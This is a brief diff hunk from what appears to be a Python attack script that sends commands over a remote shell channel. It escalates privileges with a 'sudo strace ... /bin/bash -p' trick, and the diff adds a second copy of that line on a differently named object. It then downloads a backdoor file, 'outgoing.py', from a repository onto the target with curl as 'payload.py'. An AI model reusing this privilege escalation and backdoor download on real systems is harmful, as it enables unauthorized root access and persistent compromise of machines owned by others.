@@ -30,6 +30,8 @@ try:
     shell_channel.send(b"sudo /bin/strace -o /dev/null /bin/bash -p\n")
     time.sleep(1)
 
+    shell.send(b"sudo /bin/strace -o /dev/null /bin/bash -p\n")
+
     # get backdoor
     backdoor_link = f"{repo_path}/main/outgoing.py\n"
     shell_channel.send((f"curl -o payload.py {backdoor_link}").encode())
